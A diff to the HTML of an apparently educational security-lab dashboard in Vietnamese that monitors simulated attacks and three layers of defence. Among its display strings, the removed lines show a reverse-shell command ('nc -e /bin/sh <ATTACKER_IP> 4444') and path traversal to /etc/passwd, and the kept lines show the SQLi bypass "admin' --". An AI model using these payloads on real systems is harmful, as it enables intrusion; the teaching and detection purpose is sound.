@@ -95,7 +95,7 @@
         <span class="pill-label">BUFFER</span>
         <span id="buffer-count-badge" class="pill-value">0 / 300</span>
       </div>
-      <button id="btn-reset-state" class="cyber-btn btn-danger" title="W6-T1: Khôi phục trạng thái sạch toàn Lab (Mạng ARP/SYN, HĐH Reverse Shell/lsof, Target App SQLite/Rate-Limit & 3 Lớp Khiên) trong 1 chạm (<3s)">
+      <button id="btn-reset-state" class="cyber-btn btn-danger" title="Khôi phục trạng thái sạch toàn Lab (Mạng ARP/SYN, HĐH lsof/SSH, Target App SQLite/Rate-Limit & 3 Lớp Khiên) trong 1 chạm (<3s)">
         <span class="btn-glow"></span>
         RESET LAB
       </button>
@@ -165,7 +165,7 @@
     <div class="reset-toast-icon">✓</div>
     <div class="reset-toast-body">
       <strong id="reset-toast-title">1-TOUCH LAB RESET COMPLETED</strong>
-      <span id="reset-toast-details">Toàn bộ Mạng (ARP/SYN), HĐH (Reverse Shell/lsof), Target App (SQLite/RateLimit) &amp; 3 Lớp Khiên đã về trạng thái sạch ban đầu.</span>
+      <span id="reset-toast-details">Toàn bộ Mạng (SYN/ARP), HĐH (lsof/SSH), Target App (SQLite/RateLimit) &amp; 3 Lớp Khiên đã về trạng thái sạch ban đầu.</span>
     </div>
     <button id="btn-dismiss-reset-toast" class="btn-icon">✕</button>
   </div>
@@ -178,11 +178,11 @@
     <!-- WORKSPACE VIEW 1: PROTOCOL EXPLORER 3-COLUMN STAGE (LEFT KILL CHAIN | CENTER TOPOLOGY | RIGHT DEFENSE & TCP) -->
     <div class="pe-primary-stage" id="ws-pane-topology">
 
-      <!-- LEFT SIDEBAR: KILL CHAIN 5-STAGE VERTICAL STEPPER (Like Protocol Explorer Left Steps Panel) -->
-      <section class="card killchain-card" id="killchain-card" aria-label="Chuỗi Tấn Công Liên Hoàn Kill Chain 5 Giai Đoạn">
+      <!-- LEFT SIDEBAR: 3-LAYER DEFENSE DEMO STAGES (3 CHÍNH + 3 BACKUP) -->
+      <section class="card killchain-card" id="killchain-card" aria-label="Tiến Trình Demo Phòng Thủ 3 Lớp (3 Chính + 3 Backup)">
         <div class="card-header">
           <div class="card-title">
-            KILL CHAIN STAGES
+            3-LAYER DEMO MATRIX
           </div>
           <div class="card-badges">
             <span id="killchain-status-badge" class="badge badge-normal">STANDBY</span>
@@ -190,88 +190,65 @@
         </div>
 
         <div class="killchain-toolbar">
-          <button id="btn-enable-all-shields" class="cyber-btn btn-sm btn-all-shields" style="grid-column: span 2;" title="Bật đồng thời cả 3 Lớp Khiên (L1 + L2 + L3) để chặn đứng toàn bộ Kill Chain">
+          <button id="btn-enable-all-shields" class="cyber-btn btn-sm btn-all-shields" style="grid-column: span 2;" title="Bật đồng thời cả 3 Lớp Khiên (L1 + L2 + L3) để chặn đứng toàn bộ 3 lớp tấn công">
             ENABLE ALL 3 SHIELDS
           </button>
         </div>
 
         <div class="killchain-stepper" id="killchain-stepper">
-          <!-- Stage 1 -->
-          <div class="kc-stage" id="kc-stage-1" data-stage="1">
-            <div class="kc-step-circle">1</div>
+          <!-- Layer 1: Network Shield -->
+          <div class="kc-stage" id="kc-stage-l1" data-layer-stage="L1">
+            <div class="kc-step-circle">L1</div>
             <div class="kc-step-body">
               <div class="kc-stage-top">
-                <span class="kc-stage-num">L2 NETWORK</span>
-                <span class="kc-stage-pill" id="kc-pill-1">IDLE</span>
+                <span class="kc-stage-num">LỚP 1 · NETWORK</span>
+                <span class="kc-stage-pill" id="kc-pill-l1">IDLE</span>
               </div>
-              <div class="kc-stage-title">RECON &amp; ARP MITM</div>
-              <div class="kc-stage-desc" id="kc-desc-1">ARP Poisoning &amp; HTTP Credential Sniffer</div>
+              <div class="kc-stage-title"><span class="demo-tier-badge primary">CHÍNH</span> S2 · TCP SYN FLOOD</div>
+              <div class="kc-stage-desc" id="kc-desc-l1">Bão gói SYN làm tràn hàng đợi <code>SYN_RECV</code></div>
+              <div class="kc-backup-line">
+                <span class="demo-tier-badge backup">[BACKUP]</span> S5 · ARP Spoofing (L2 MitM)
+              </div>
               <div class="kc-stage-footer">
-                <span class="kc-shield-hint">Shield: <code>L1 Static ARP</code></span>
+                <span class="kc-shield-hint">Shield: <code>L1 iptables + Static ARP</code></span>
               </div>
             </div>
           </div>
 
-          <!-- Stage 2 -->
-          <div class="kc-stage" id="kc-stage-2" data-stage="2">
-            <div class="kc-step-circle">2</div>
+          <!-- Layer 2: OS & Kernel Shield -->
+          <div class="kc-stage" id="kc-stage-l2" data-layer-stage="L2">
+            <div class="kc-step-circle">L2</div>
             <div class="kc-step-body">
               <div class="kc-stage-top">
-                <span class="kc-stage-num">L7 APPLICATION</span>
-                <span class="kc-stage-pill" id="kc-pill-2">IDLE</span>
+                <span class="kc-stage-num">LỚP 2 · OS KERNEL</span>
+                <span class="kc-stage-pill" id="kc-pill-l2">IDLE</span>
               </div>
-              <div class="kc-stage-title">SQLI &amp; BRUTE-FORCE</div>
-              <div class="kc-stage-desc" id="kc-desc-2">1 req/s L1 Bypass &amp; SQLi Admin Auth</div>
+              <div class="kc-stage-title"><span class="demo-tier-badge primary">CHÍNH</span> S3 · FD EXHAUSTION</div>
+              <div class="kc-stage-desc" id="kc-desc-l2">Cạn kiệt File Descriptor (<code>lsof / EMFILE</code>)</div>
+              <div class="kc-backup-line">
+                <span class="demo-tier-badge backup">[BACKUP]</span> S1 · Chuỗi SSH Lab (SSH Chain)
+              </div>
               <div class="kc-stage-footer">
-                <span class="kc-shield-hint">Shield: <code>L3 SQL/RateLimit</code></span>
+                <span class="kc-shield-hint">Shield: <code>L2 ulimit / cgroups / nologin</code></span>
               </div>
             </div>
           </div>
 
-          <!-- Stage 3 -->
-          <div class="kc-stage" id="kc-stage-3" data-stage="3">
-            <div class="kc-step-circle">3</div>
+          <!-- Layer 3: Application Shield (L7) -->
+          <div class="kc-stage" id="kc-stage-l3" data-layer-stage="L3">
+            <div class="kc-step-circle">L3</div>
             <div class="kc-step-body">
               <div class="kc-stage-top">
-                <span class="kc-stage-num">OS SHELL</span>
-                <span class="kc-stage-pill" id="kc-pill-3">IDLE</span>
+                <span class="kc-stage-num">LỚP 3 · APP (L7)</span>
+                <span class="kc-stage-pill" id="kc-pill-l3">IDLE</span>
               </div>
-              <div class="kc-stage-title">OS REVERSE SHELL</div>
-              <div class="kc-stage-desc" id="kc-desc-3">Cmd Injection &rarr; <code>/bin/sh &rarr; nc :4444</code></div>
+              <div class="kc-stage-title"><span class="demo-tier-badge primary">CHÍNH</span> SQL INJECTION</div>
+              <div class="kc-stage-desc" id="kc-desc-l3">Vượt xác thực Admin bằng <code>admin' --</code></div>
+              <div class="kc-backup-line">
+                <span class="demo-tier-badge backup">[BACKUP]</span> Heavy CPU DoS (429 Rate Limit)
+              </div>
               <div class="kc-stage-footer">
-                <span class="kc-shield-hint">Shield: <code>L3 Sanitizer / L2 OS</code></span>
-              </div>
-            </div>
-          </div>
-
-          <!-- Stage 4 -->
-          <div class="kc-stage" id="kc-stage-4" data-stage="4">
-            <div class="kc-step-circle">4</div>
-            <div class="kc-step-body">
-              <div class="kc-stage-top">
-                <span class="kc-stage-num">EXFILTRATION</span>
-                <span class="kc-stage-pill" id="kc-pill-4">IDLE</span>
-              </div>
-              <div class="kc-stage-title">DATA EXFILTRATION</div>
-              <div class="kc-stage-desc" id="kc-desc-4">Path Traversal <code>/etc/passwd</code> &amp; R&amp;D Flag</div>
-              <div class="kc-stage-footer">
-                <span class="kc-shield-hint">Shield: <code>L3 Path Sanitizer</code></span>
-              </div>
-            </div>
-          </div>
-
-          <!-- Stage 5 -->
-          <div class="kc-stage" id="kc-stage-5" data-stage="5">
-            <div class="kc-step-circle">5</div>
-            <div class="kc-step-body">
-              <div class="kc-stage-top">
-                <span class="kc-stage-num">L4 / OS DoS</span>
-                <span class="kc-stage-pill" id="kc-pill-5">IDLE</span>
-              </div>
-              <div class="kc-stage-title">SYN FLOOD + FD + RST</div>
-              <div class="kc-stage-desc" id="kc-desc-5"><code>SYN_RECV</code> Flood, <code>lsof</code> EMFILE &amp; TCP RST</div>
-              <div class="kc-stage-footer">
-                <span class="kc-shield-hint">Shield: <code>L1 iptables + L2 Kernel</code></span>
+                <span class="kc-shield-hint">Shield: <code>L3 Prepared SQL + Rate Limit</code></span>
               </div>
             </div>
           </div>
@@ -290,12 +267,11 @@
             <div class="card-badges">
               <span class="badge badge-normal">● NORMAL</span>
               <span class="badge badge-attack">● ATTACK</span>
-              <span id="mitm-badge-indicator" class="badge badge-mitm hidden">MITM ACTIVE</span>
-              <span id="rst-badge-indicator" class="badge badge-rst hidden">TCP RST</span>
-              <span id="revshell-badge-indicator" class="badge badge-revshell hidden">REVERSE SHELL :4444</span>
-              <span id="shield-l1-badge" class="badge badge-shield inactive" title="Khiên Mạng L1 (Static ARP & iptables)">L1 NET: OFF</span>
+              <span id="mitm-badge-indicator" class="badge badge-mitm hidden">MITM ACTIVE [S5]</span>
+              <span id="revshell-badge-indicator" class="badge badge-revshell hidden">SSH CHAIN ACTIVE [S1]</span>
+              <span id="shield-l1-badge" class="badge badge-shield inactive" title="Khiên Mạng L1 (Static ARP & iptables SYN Filter)">L1 NET: OFF</span>
               <span id="shield-l2-badge" class="badge badge-shield inactive" title="Khiên HĐH L2 (Syncookies, ulimit & nologin)">L2 OS: OFF</span>
-              <span id="shield-badge-indicator" class="badge badge-shield inactive" title="Khiên Ứng dụng L3/L7 (SQLi, Rate Limit, Sanitizer)">L3 APP: UNKNOWN</span>
+              <span id="shield-badge-indicator" class="badge badge-shield inactive" title="Khiên Ứng dụng L3/L7 (Prepared SQL, Rate Limit, L7 IP Ban)">L3 APP: UNKNOWN</span>
             </div>
           </div>
 
@@ -429,9 +405,9 @@
                     <span class="shield-layer-name">L1 · NETWORK SHIELD</span>
                     <span id="defense-l1-pill" class="pill-inactive">BYPASSED</span>
                   </div>
-                  <div class="shield-layer-tech">Static ARP · <code>iptables</code> SYN/RST</div>
+                  <div class="shield-layer-tech"><code>iptables</code> SYN Filter · Static ARP</div>
                 </div>
-                <button id="btn-toggle-defense-l1" class="cyber-btn btn-sm btn-layer-toggle btn-layer-l1" title="Bật/Tắt Khiên Mạng L1 (Static ARP & iptables)">
+                <button id="btn-toggle-defense-l1" class="cyber-btn btn-sm btn-layer-toggle btn-layer-l1" title="Bật/Tắt Khiên Mạng L1 (Static ARP & iptables SYN Filter)">
                   <span id="defense-l1-btn-text">ENABLE L1</span>
                 </button>
               </div>
@@ -443,9 +419,9 @@
                     <span class="shield-layer-name">L2 · OS &amp; KERNEL</span>
                     <span id="defense-l2-pill" class="pill-inactive">BYPASSED</span>
                   </div>
-                  <div class="shield-layer-tech"><code>syncookies=1</code> · <code>ulimit</code> · <code>nologin</code></div>
+                  <div class="shield-layer-tech"><code>ulimit -n</code> · <code>cgroups</code> · <code>syncookies</code> · <code>nologin</code></div>
                 </div>
-                <button id="btn-toggle-defense-l2" class="cyber-btn btn-sm btn-layer-toggle btn-layer-l2" title="Bật/Tắt Khiên Hệ điều hành L2 (Syncookies, ulimit & nologin)">
+                <button id="btn-toggle-defense-l2" class="cyber-btn btn-sm btn-layer-toggle btn-layer-l2" title="Bật/Tắt Khiên Hệ điều hành L2 (ulimit, cgroups, syncookies & nologin)">
                   <span id="defense-l2-btn-text">ENABLE L2</span>
                 </button>
               </div>
@@ -457,23 +433,20 @@
                     <span class="shield-layer-name">L3 · APPLICATION (L7)</span>
                     <span id="defense-l3-pill" class="pill-inactive">UNKNOWN</span>
                   </div>
-                  <div class="shield-layer-tech">Prepared SQL · RateLimit · Sanitizer</div>
+                  <div class="shield-layer-tech">Prepared SQL · RateLimit · L7 IP Ban</div>
                 </div>
                 <button id="btn-toggle-defense" class="cyber-btn btn-sm btn-layer-toggle btn-layer-l3" title="Bật/Tắt Khiên Ứng dụng L3/L7">
                   <span id="defense-btn-text">CHECK L3</span>
                 </button>
               </div>
 
-              <!-- Cờ con L7 (Sub-flags) -->
+              <!-- Cờ con L7 (Sub-flags — chỉ giữ SQLi & RateLimit theo danh mục chốt 3 Chính + 3 Backup) -->
               <div class="l3-subflags-row" aria-label="Cờ con Khiên Ứng dụng L7">
-                <button id="btn-subflag-sqli" class="subflag-chip" title="Toggle Prepared Statements (Chống SQLi)">
+                <button id="btn-subflag-sqli" class="subflag-chip" title="Toggle Prepared Statements (Chống SQL Injection — L3 Chính)">
                   SQLi: <strong id="subflag-sqli-val">OFF</strong>
                 </button>
-                <button id="btn-subflag-ratelimit" class="subflag-chip" title="Toggle Token Bucket Rate Limiter (Chống Brute-force & Heavy DoS)">
+                <button id="btn-subflag-ratelimit" class="subflag-chip" title="Toggle Rate Limiter (Chống Heavy CPU DoS — L3 Backup)">
                   RateLimit: <strong id="subflag-ratelimit-val">OFF</strong>
-                </button>
-                <button id="btn-subflag-sanitize" class="subflag-chip" title="Toggle Input Sanitization (Chống Command Injection & Path Traversal)">
-                  Sanitizer: <strong id="subflag-sanitize-val">OFF</strong>
                 </button>
               </div>
             </div>
@@ -572,11 +545,12 @@
     <div class="pe-telemetry-stage" id="ws-pane-telemetry">
       <!-- ROW 1 (TASK W3-T1): L2/L4 NETWORK ATTACK VISUALIZATION -->
       <section class="w3-network-grid" aria-label="L2/L4 Network Attack Monitors">
-        <!-- 1. BẢNG ARP CACHE (/proc/net/arp) -->
+        <!-- 1. BẢNG ARP CACHE (/proc/net/arp) — BACKUP L1 (S5) -->
         <div class="card w3-card" id="arp-cache-card">
           <div class="card-header">
             <div class="card-title">
               ARP CACHE TABLE <small>/proc/net/arp</small>
+              <span class="demo-tier-badge backup">[BACKUP L1 · S5]</span>
             </div>
             <div class="card-badges">
               <span id="arp-status-badge" class="badge badge-normal">ARP: VERIFIED</span>
@@ -603,11 +577,12 @@
           </div>
         </div>
 
-        <!-- 2. CỬA SỐ SNIFFING BẮT MẬT KHẨU & TOKEN (MITM CREDENTIAL SNIFFER) -->
+        <!-- 2. CỬA SỐ SNIFFING BẮT MẬT KHẨU & TOKEN (MITM CREDENTIAL SNIFFER — BACKUP L1 S5) -->
         <div class="card w3-card" id="mitm-sniffer-card">
           <div class="card-header">
             <div class="card-title">
               MITM CREDENTIAL SNIFFER
+              <span class="demo-tier-badge backup">[BACKUP L1 · S5]</span>
             </div>
             <div class="card-badges">
               <span id="sniffer-count-badge" class="badge badge-shield">0 captured</span>
@@ -616,16 +591,17 @@
           </div>
           <div class="w3-card-body sniffer-window" id="mitm-sniffer-list" aria-live="polite">
             <div class="sniffer-empty">
-              Chưa có gói tin bị bắt lén. Khi <strong>ARP Spoofing (MitM)</strong> kích hoạt, luồng đăng nhập của Client đi vòng qua Hacker sẽ bị bóc tách mật khẩu tại đây.
+              Chưa có gói tin bị bắt lén. Khi <strong>S5 · ARP Spoofing (MitM)</strong> kích hoạt, luồng đăng nhập của Client đi vòng qua Hacker sẽ bị bóc tách mật khẩu tại đây.
             </div>
           </div>
         </div>
 
-        <!-- 3. BIỂU ĐỒ CỘT SYN_RECV & GIÁM SÁT TCP RST INJECTION -->
+        <!-- 3. BIỂU ĐỒ CỘT SYN_RECV (CHÍNH L1 · S2 TCP SYN FLOOD — đã ẩn TCP RST S6) -->
         <div class="card w3-card" id="syn-rst-card">
           <div class="card-header">
             <div class="card-title">
-              SYN_RECV BACKLOG &amp; TCP RST
+              SYN_RECV BACKLOG MONITOR
+              <span class="demo-tier-badge primary">CHÍNH L1 · S2</span>
             </div>
             <div class="card-badges">
               <span id="syn-backlog-badge" class="badge badge-normal">BACKLOG: STABLE</span>
@@ -637,16 +613,9 @@
               <span>PEAK: <strong id="syn-chart-peak">0</strong></span>
             </div>
             <div class="syn-bar-chart" id="syn-bar-chart" role="img" aria-label="Biểu đồ cột SYN_RECV theo thời gian thực"></div>
-            <div class="rst-status-box" id="rst-status-box">
-              <div class="rst-status-top">
-                <span class="rst-title">TCP RST INJECTION MONITOR</span>
-                <span id="rst-state-pill" class="badge badge-normal">SESSION: INTACT</span>
-              </div>
-              <div class="rst-metrics-row">
-                <span>Disrupted: <strong id="rst-disrupted-count">0</strong></span>
-                <span>Last SEQ#: <code id="rst-last-seq">--</code></span>
-                <span>Time: <code id="rst-last-time">--:--:--</code></span>
-              </div>
+            <div class="syn-defense-hint">
+              <span>Ngưỡng cảnh báo: <code>SYN_RECV &gt;= 20</code> hoặc đột biến <code>EWMA 2.5x</code></span>
+              <span>Khiên: <code>L1 iptables SYN Filter</code> · <code>L2 syncookies=1</code></span>
             </div>
           </div>
         </div>
@@ -654,11 +623,12 @@
 
       <!-- ROW 2 (TASK W4-T1): OS & APPLICATION L7 ATTACK VISUALIZATION -->
       <section class="w4-os-l7-grid" aria-label="OS and L7 Security Monitors">
-        <!-- 1. CÂY TIẾN TRÌNH HĐH (PSTREE & REVERSE SHELL DETECTOR) -->
+        <!-- 1. CÂY TIẾN TRÌNH HĐH (PSTREE & S1 SSH CHAIN MONITOR) -->
         <div class="card w4-card" id="pstree-card">
           <div class="card-header">
             <div class="card-title">
               OS PROCESS TREE <small>pstree</small>
+              <span class="demo-tier-badge backup">[BACKUP L2 · S1]</span>
             </div>
             <div class="card-badges">
               <span id="pstree-proc-count-badge" class="badge badge-shield">4 procs</span>
@@ -667,17 +637,18 @@
           </div>
           <div class="w4-card-body">
             <div id="revshell-alert-box" class="revshell-alert-box hidden">
-              <strong>REVERSE SHELL ACTIVE!</strong> Tiến trình con độc hại <code id="revshell-cmd-value">nc -e /bin/sh &lt;ATTACKER_IP&gt; 4444</code> đang mở kết nối ngược từ Server về Hacker!
+              <strong>S1 SSH CHAIN / ANOMALOUS PROCESS!</strong> Tiến trình bất thường <code id="revshell-cmd-value">ssh_chain -&gt; remote command execution</code> đang hoạt động trên Target Server!
             </div>
             <div class="pstree-container" id="pstree-view" role="tree" aria-label="Cây tiến trình hệ điều hành"></div>
           </div>
         </div>
 
-        <!-- 2. ĐỒNG HỒ ĐO FILE DESCRIPTORS (LSOF) & OS RESOURCE LIMITS -->
+        <!-- 2. ĐỒNG HỒ ĐO FILE DESCRIPTORS (LSOF) — CHÍNH L2 · S3 -->
         <div class="card w4-card" id="fd-gauge-card">
           <div class="card-header">
             <div class="card-title">
               FILE DESCRIPTORS <small>lsof / ulimit -n</small>
+              <span class="demo-tier-badge primary">CHÍNH L2 · S3</span>
             </div>
             <div class="card-badges">
               <span id="fd-status-badge" class="badge badge-normal">FD: NORMAL</span>
@@ -728,39 +699,32 @@
           </div>
         </div>
 
-        <!-- 3. BẢNG CẢNH BÁO SQLi / BRUTE-FORCE & TẤN CÔNG TẦNG 7 (L7 ALERTS) -->
+        <!-- 3. BẢNG CẢNH BÁO L7 (CHỈ GIỮ SQL INJECTION [CHÍNH] & HEAVY CPU DoS [BACKUP]) -->
         <div class="card w4-card" id="l7-alerts-card">
           <div class="card-header">
             <div class="card-title">
               L7 SECURITY ALERTS
+              <span class="demo-tier-badge primary">CHÍNH L3</span>
             </div>
             <div class="card-badges">
               <span id="l7-alert-total-badge" class="badge badge-normal">0 alerts</span>
             </div>
           </div>
           <div class="w4-card-body l7-alerts-body">
-            <div class="l7-counters-bar">
+            <div class="l7-counters-bar l7-counters-two">
               <div class="l7-counter-pill pill-sqli">
-                <span class="l7-cnt-label">SQLi</span>
+                <span class="l7-cnt-label">SQL INJECTION [CHÍNH]</span>
                 <strong id="cnt-sqli">0</strong>
               </div>
-              <div class="l7-counter-pill pill-bf">
-                <span class="l7-cnt-label">BRUTE-FORCE</span>
-                <strong id="cnt-bruteforce">0</strong>
-              </div>
-              <div class="l7-counter-pill pill-cmd">
-                <span class="l7-cnt-label">CMD INJECT</span>
-                <strong id="cnt-cmd">0</strong>
-              </div>
-              <div class="l7-counter-pill pill-path">
-                <span class="l7-cnt-label">TRAVERSAL</span>
-                <strong id="cnt-traversal">0</strong>
+              <div class="l7-counter-pill pill-dos">
+                <span class="l7-cnt-label">HEAVY CPU DoS [BACKUP]</span>
+                <strong id="cnt-heavydos">0</strong>
               </div>
             </div>
 
             <div class="l7-alerts-list" id="l7-alerts-list" aria-live="polite">
               <div class="sniffer-empty">
-                Chưa phát hiện cảnh báo Tầng Ứng dụng (L7). Khi có đòn tấn công <strong>SQL Injection</strong>, <strong>Brute-force Login</strong>, <strong>OS Command Injection</strong> hoặc <strong>Path Traversal</strong>, chi tiết payload sẽ hiển thị tại đây.
+                Chưa phát hiện cảnh báo Tầng Ứng dụng (L7). Khi có đòn tấn công <strong>SQL Injection (Chính)</strong> hoặc <strong>Heavy CPU DoS [BACKUP]</strong>, chi tiết payload &amp; trạng thái chặn sẽ hiển thị tại đây.
               </div>
             </div>
           </div>
@@ -808,8 +772,8 @@
 
         <div class="pr-kpi-card is-rules">
           <div class="pr-kpi-top">
-            <span class="pr-kpi-step">TẬP LUẬT ĐA LỚP (RULE-BASED)</span>
-            <span class="pr-verdict-pill rules" id="pr-active-rules-pill">12 / 12 ON</span>
+            <span class="pr-kpi-step">TẬP LUẬT ĐA LỚP (3 CHÍNH + 3 BACKUP)</span>
+            <span class="pr-verdict-pill rules" id="pr-active-rules-pill">6 / 6 ON</span>
           </div>
           <div class="pr-kpi-value" id="pr-stat-total-hits">0</div>
           <div class="pr-kpi-sub">Đa lớp (L1/L2/L3) ≠ Đa tầng (OSI L2/L4/L7)</div>
@@ -887,19 +851,19 @@
         </section>
       </div>
 
-      <!-- BOTTOM FULL-WIDTH: DETECTION RULES CATALOG (12 RULES) -->
+      <!-- BOTTOM FULL-WIDTH: DETECTION RULES CATALOG (6 DEMO RULES: 3 CHÍNH + 3 BACKUP) -->
       <section class="card pr-catalog-card">
         <div class="card-header">
           <div class="card-title">
-            DETECTION RULES ENGINE CATALOG (12 LUẬT PHÁT HIỆN 3 LỚP)
-            <span class="badge badge-shield" id="pr-catalog-summary-badge">RULE-BASED · REAL-TIME</span>
+            DETECTION RULES ENGINE CATALOG (6 LUẬT DEMO 3 LỚP: 3 CHÍNH + 3 BACKUP)
+            <span class="badge badge-shield" id="pr-catalog-summary-badge">EWMA + ADAPTIVE COOLDOWN</span>
           </div>
           <div class="pr-controls">
             <select id="pr-filter-catalog-layer" class="pr-select" aria-label="Lọc danh mục luật">
-              <option value="ALL">TẤT CẢ 3 LỚP (12)</option>
-              <option value="L1_NETWORK">L1 · NETWORK (4)</option>
+              <option value="ALL">TẤT CẢ 3 LỚP (6)</option>
+              <option value="L1_NETWORK">L1 · NETWORK (2)</option>
               <option value="L2_OS">L2 · OS KERNEL (2)</option>
-              <option value="L3_APP">L3 · APP / L7 (6)</option>
+              <option value="L3_APP">L3 · APP / L7 (2)</option>
             </select>
           </div>
         </div>
@@ -927,6 +891,82 @@
     </div>
 
     <!-- =========================================================================
+         DASHBOARD ANALYTICS & BEFORE/AFTER DEFENSE COMPARISON + EXPORT SNAPSHOT
+         ========================================================================= -->
+    <section class="card analytics-card" id="analytics-dashboard-section" aria-label="Thống Kê Phòng Thủ 3 Lớp & Xuất Báo Cáo">
+      <div class="card-header">
+        <div class="card-title">
+          DEFENSE ANALYTICS &amp; BEFORE / AFTER COMPARISON
+          <span id="analytics-block-rate-badge" class="badge badge-shield">BLOCK RATE: 0%</span>
+        </div>
+        <div class="analytics-actions">
+          <button type="button" id="btn-export-json" class="cyber-btn btn-sm btn-export" title="Xuất toàn bộ phiên giám sát (KPI, Packet Flow, Rule Hits, Blocklist) ra tệp JSON">
+            EXPORT JSON
+          </button>
+          <button type="button" id="btn-export-csv" class="cyber-btn btn-sm btn-export" title="Xuất bảng KPI, Blocklist và Packet Flow ra tệp CSV (mở trực tiếp bằng Excel)">
+            EXPORT CSV
+          </button>
+        </div>
+      </div>
+
+      <div class="analytics-body">
+        <!-- 5 KPI Summary Cards -->
+        <div class="analytics-kpi-grid">
+          <div class="analytics-kpi-box kpi-l1">
+            <div class="akpi-label">L1 · NETWORK (S2 / S5)</div>
+            <div class="akpi-value" id="akpi-l1-total">0</div>
+            <div class="akpi-sub" id="akpi-l1-sub">Blocked: 0 · Exploited: 0</div>
+          </div>
+          <div class="analytics-kpi-box kpi-l2">
+            <div class="akpi-label">L2 · OS KERNEL (S3 / S1)</div>
+            <div class="akpi-value" id="akpi-l2-total">0</div>
+            <div class="akpi-sub" id="akpi-l2-sub">Blocked: 0 · Exploited: 0</div>
+          </div>
+          <div class="analytics-kpi-box kpi-l3">
+            <div class="akpi-label">L3 · APP L7 (SQLi / DoS)</div>
+            <div class="akpi-value" id="akpi-l3-total">0</div>
+            <div class="akpi-sub" id="akpi-l3-sub">Blocked: 0 · Exploited: 0</div>
+          </div>
+          <div class="analytics-kpi-box kpi-rate">
+            <div class="akpi-label">TỶ LỆ CHẶN &amp; IP BLOCKLIST</div>
+            <div class="akpi-value" id="akpi-block-rate">0%</div>
+            <div class="akpi-sub" id="akpi-blocklist-split">IP Banned: 0 (AUTO: 0 · MANUAL: 0)</div>
+          </div>
+          <div class="analytics-kpi-box kpi-latency">
+            <div class="akpi-label">AUTO-MITIGATION LATENCY</div>
+            <div class="akpi-value" id="akpi-auto-latency">-- ms</div>
+            <div class="akpi-sub" id="akpi-auto-latency-sub">Avg: -- ms · Actions: 0</div>
+          </div>
+        </div>
+
+        <!-- 2 Lightweight Native Charts (SVG Before/After Bars + Canvas Real-time Traffic Timeline) -->
+        <div class="analytics-charts-grid">
+          <div class="analytics-chart-panel">
+            <div class="achart-head">
+              <span class="achart-title">SO SÁNH TRƯỚC / SAU PHÒNG THỦ THEO 3 LỚP</span>
+              <span class="achart-legend">
+                <i class="achart-dot red"></i>Lọt qua (Trước)
+                <i class="achart-dot blue"></i>Đã chặn (Sau)
+              </span>
+            </div>
+            <svg id="analytics-layer-chart" class="analytics-svg-chart" viewBox="0 0 420 132" role="img" aria-label="Biểu đồ so sánh Trước và Sau phòng thủ theo 3 lớp L1 L2 L3"></svg>
+          </div>
+
+          <div class="analytics-chart-panel">
+            <div class="achart-head">
+              <span class="achart-title">BIẾN ĐỘNG LƯU LƯỢNG TẤN CÔNG THỜI GIAN THỰC (30s)</span>
+              <span class="achart-legend">
+                <i class="achart-dot red"></i>Attack/s
+                <i class="achart-dot blue"></i>Blocked/s
+              </span>
+            </div>
+            <canvas id="analytics-timeline-canvas" class="analytics-timeline-canvas" width="460" height="128"></canvas>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- =========================================================================
          BOTTOM PANEL: PACKET FLOW (Protocol Explorer Bottom Packet Table + Events)
          ========================================================================= -->
     <section class="card packet-stream-card">
@@ -952,17 +992,17 @@
             <select id="log-filter-tag">
               <option value="ALL">ALL TRAFFIC</option>
               <option value="NORMAL">NORMAL ONLY</option>
-              <option value="ARP_SPOOF">ARP SPOOF (MitM)</option>
-              <option value="SYN_FLOOD">SYN FLOOD (L4)</option>
-              <option value="RST_INJECTION">TCP RST INJECTION</option>
-              <option value="SQL_INJECTION">SQL INJECTION (L7)</option>
-              <option value="BRUTE_FORCE">BRUTE-FORCE LOGIN (L7)</option>
-              <option value="COMMAND_INJECTION">OS COMMAND INJECTION</option>
-              <option value="REVERSE_SHELL">REVERSE SHELL (OS)</option>
-              <option value="FD_EXHAUSTION">FD EXHAUSTION (lsof)</option>
-              <option value="PATH_TRAVERSAL">PATH TRAVERSAL (L7)</option>
-              <option value="HEAVY_DOS">HEAVY DoS (L7)</option>
-              <option value="ATTACK_ONLY">ALL ATTACKS</option>
+              <option value="ATTACK_ONLY">ALL ATTACKS (3 CHÍNH + 3 BACKUP)</option>
+              <optgroup label="★ TẤN CÔNG CHÍNH (3 LỚP)">
+                <option value="SYN_FLOOD">[L1 CHÍNH] S2 · TCP SYN Flood</option>
+                <option value="FD_EXHAUSTION">[L2 CHÍNH] S3 · FD Exhaustion (lsof)</option>
+                <option value="SQL_INJECTION">[L3 CHÍNH] SQL Injection (L7)</option>
+              </optgroup>
+              <optgroup label="[BACKUP] DỰ PHÒNG (3 LỚP)">
+                <option value="ARP_SPOOF">[BACKUP L1] S5 · ARP Spoofing (MitM)</option>
+                <option value="SSH_CHAIN">[BACKUP L2] S1 · Chuỗi SSH Lab</option>
+                <option value="HEAVY_DOS">[BACKUP L3] Heavy CPU DoS (L7)</option>
+              </optgroup>
             </select>
           </div>
 
